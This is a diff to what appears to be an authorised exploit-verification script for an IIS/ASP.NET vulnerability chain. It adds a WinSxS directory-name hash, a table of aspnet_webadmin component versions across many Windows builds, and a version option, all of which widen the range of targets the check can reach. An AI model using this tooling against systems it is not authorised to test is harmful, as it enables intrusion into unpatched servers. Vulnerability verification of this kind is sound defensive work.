@@ -76,19 +76,93 @@ UA = "nemesiis-verify/1.0 (authorised exploit verification)"
 MARKER_RE = re.compile(r"\A[A-Za-z0-9._-]{1,64}\Z")
 
 # The page the chain compiles: default.aspx of the "aspnet_webadmin" WinSxS
-# component. The directory name carries the component version and a hash, so
-# it differs between Windows builds. Every name here is tried in turn; a name
-# that does not exist on the target just answers 404.
-DEFAULT_WINSXS = (                      # the public writeup's example
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_"
-    "4.0.15920.100_none_e62aa92153a1f37b"
+# component. The directory name is
+#   <arch>_netfx4-aspnet_webadmin_<token>_<version>_none_<hash>
+# and the hash is derived from the other parts (winsxs_name below), so a
+# component version number is all that is needed to build the name. The
+# version differs between Windows builds. Every candidate is tried in turn;
+# one that does not exist on the target just answers 404.
+WINSXS_COMPONENT = "netfx4-aspnet_webadmin"
+WINSXS_TOKEN = "b03f5f7f11d50a3a"
+WINSXS_ARCHS = ("x86", "amd64")
+VERSION_RE = re.compile(r"\A\d{1,5}(\.\d{1,5}){3}\Z")
+
+# (version, where it is found, evidence). "lab" = this script returned
+# VULNERABLE against that system; "public" = listed in public checkers for this
+# CVE (nuclei-templates, PoC repositories) and not run here. Every public
+# directory name that was available with its hash matched winsxs_name().
+NETFX4_VERSIONS = (
+    ("4.0.15920.100", "writeup example; .NET 4.8.1 on Windows 11 24H2+", "public"),
+    ("4.0.15806.0", "Windows Server 2022, Windows 11 21H2", "lab 2026-12-09"),
+    ("4.0.15912.0", "Windows Server 2025, Windows 11 22H2-24H2", "public"),
+    ("4.0.15713.0", "Windows Server 2019, Windows 10 1809", "public"),
+    ("4.0.14305.0", "Windows Server 2016, Windows 10 1607", "public"),
+    ("4.0.15805.0", "Windows 10 1903-22H2", "public"),
+    ("4.0.15671.0", "Windows 10 1803", "public"),
+    ("4.0.15840.3", ".NET 4.8.1 offline installer", "public"),
+    ("4.0.15744.161", ".NET 4.8 offline installer", "public"),
+    ("4.0.15552.17062", ".NET 4.7.2 offline installer", "public"),
+    ("4.0.14928.17072", ".NET 4.7.1 offline installer", "public"),
+    ("4.0.14320.17035", ".NET 4.7 offline installer", "public"),
+    ("4.0.10608.17020", ".NET 4.6.2 offline installer", "public"),
+    # Windows 8 / 8.1 / Server 2012 / 2012 R2 (no fix listed for 2012 / R2)
+    ("4.0.9696.16561", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9680.16462", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9664.16426", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9648.17035", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9632.17020", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9296.16561", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9280.16462", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9264.16426", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9248.17035", "Windows 8.x / Server 2012 family", "public"),
+    ("4.0.9232.17020", "Windows 8.x / Server 2012 family", "public"),
 )
-KNOWN_WINSXS = (
-    DEFAULT_WINSXS,
-    # Windows Server 2022 (20348), confirmed on the lab host 2026-12-09
-    "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
-    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
+# The .NET 2.0/3.5 copy of the same tool ("netfx-", versioned like the OS). It
+# is only another file to compile; present where the 3.5 payload is on disk.
+NETFX2_COMPONENT = "netfx-aspnet_webadmin"
+NETFX2_VERSIONS = (
+    ("10.0.19041.1", "Windows 10 2004-22H2", "public"),
+    ("10.0.17134.1", "Windows 10 1803", "public"),
+    ("10.0.14393.0", "Windows Server 2016, Windows 10 1607", "public"),
+    ("6.3.9600.16384", "Windows 8.1 / Server 2012 R2", "public"),
 )
+KNOWN_VERSIONS = tuple(v for v, _, _ in NETFX4_VERSIONS + NETFX2_VERSIONS)
+
+
+def _sxs_hash_str(text: str) -> int:
+    parts = [0, 0, 0, 0]
+    for i, ch in enumerate(text.lower()):
+        parts[i % 4] = (parts[i % 4] * 0x1003F + ord(ch)) & 0xFFFFFFFF
+    return (parts[0] * 0x1E5FFFFFD27 + parts[1] * 0xFFFFFFDC00000051
+            + parts[2] * 0x1FFFFFFF7 + parts[3]) & 0xFFFFFFFFFFFFFFFF
+
+
+def winsxs_name(arch: str, version: str, component: str = "") -> str:
+    """WinSxS directory name of the webadmin component for one version.
+
+    Without `component` the family follows from the version: 4.x is the
+    .NET 4 component, anything else the .NET 2.0/3.5 one.
+    """
+    if not component:
+        component = (WINSXS_COMPONENT if version.startswith("4.")
+                     else NETFX2_COMPONENT)
+    total = 0
+    for key, value in (("name", component), ("version", version),
+                       ("publickeytoken", WINSXS_TOKEN),
+                       ("processorarchitecture", arch)):
+        pair = (_sxs_hash_str(key) * 0x1FFFFFFF7 + _sxs_hash_str(value))
+        total = (total * 0x1FFFFFFF7 + pair) & 0xFFFFFFFFFFFFFFFF
+    return (f"{arch}_{component}_{WINSXS_TOKEN}_{version}_none_"
+            f"{total:016x}")
+
+
+def winsxs_candidates(versions) -> list:
+    """x86 names for every version first, then the amd64 ones."""
+    return [winsxs_name(arch, ver) for arch in WINSXS_ARCHS for ver in versions]
+
+
+DEFAULT_WINSXS = winsxs_name("x86", KNOWN_VERSIONS[0])
+KNOWN_WINSXS = tuple(winsxs_candidates(KNOWN_VERSIONS))
 WINSXS_RE = re.compile(r"\A[A-Za-z0-9._-]{1,200}\Z")
 
 EXIT_NOT_CONFIRMED, EXIT_VULNERABLE, EXIT_ERROR, EXIT_INCONCLUSIVE = 0, 1, 2, 3
@@ -317,6 +391,10 @@ def main(argv=None) -> int:
                     help="WinSxS component directory to try; repeatable. "
                          "Default: every name in the built-in list. Take the "
                          "host's own from Get-NemesIISHostState.ps1.")
+    ap.add_argument("--winsxs-version", action="append", metavar="VER",
+                    help="component version to try in addition to the "
+                         "built-in ones, e.g. 4.0.15806.0; repeatable. The "
+                         "x86 and amd64 directory names are derived from it.")
     ap.add_argument("--timeout", type=float, default=30.0,
                     help="seconds per request (default 30; the first hit "
                          "compiles a page, which takes a few seconds)")
@@ -332,7 +410,18 @@ def main(argv=None) -> int:
               file=sys.stderr)
         return EXIT_ERROR
 
-    components = list(dict.fromkeys(args.winsxs_component or KNOWN_WINSXS))
+    for ver in args.winsxs_version or ():
+        if not VERSION_RE.match(ver):
+            print(f"bad --winsxs-version: {ver!r} (expected a.b.c.d)",
+                  file=sys.stderr)
+            return EXIT_ERROR
+    if args.winsxs_component:
+        components = (list(args.winsxs_component)
+                      + winsxs_candidates(args.winsxs_version or ()))
+    else:
+        versions = list(args.winsxs_version or ()) + list(KNOWN_VERSIONS)
+        components = winsxs_candidates(dict.fromkeys(versions))
+    components = list(dict.fromkeys(components))
     for comp in components:
         if not WINSXS_RE.match(comp):
             print(f"bad --winsxs-component: {comp!r} (a directory name, "
